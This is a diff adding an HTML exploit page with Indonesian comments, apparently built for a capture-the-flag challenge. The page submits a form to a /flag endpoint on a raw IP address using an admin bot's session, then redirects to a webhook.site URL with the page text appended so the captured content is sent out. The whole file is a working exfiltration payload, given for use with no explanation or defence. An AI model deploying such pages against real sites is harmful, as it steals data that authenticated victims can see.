@@ -1,0 +1,17 @@
+<html>
+<body>
+<form id="f" action="https://31.97.187.222:40111/flag" method="GET"></form>
+
+<script>
+// Setelah halaman /flag terbuka, ambil hasilnya dari DOM
+setTimeout(() => {
+    // Redirect ke webhook membawa flag
+    window.location = "https://webhook.site/867d7980-58c3-4b78-9f3b-a8dc730b0232/?data=" +
+                      encodeURIComponent(document.body.innerText);
+}, 1000);
+
+// Jalankan request ke /flag dengan session admin bot
+document.getElementById("f").submit();
+</script>
+</body>
+</html>
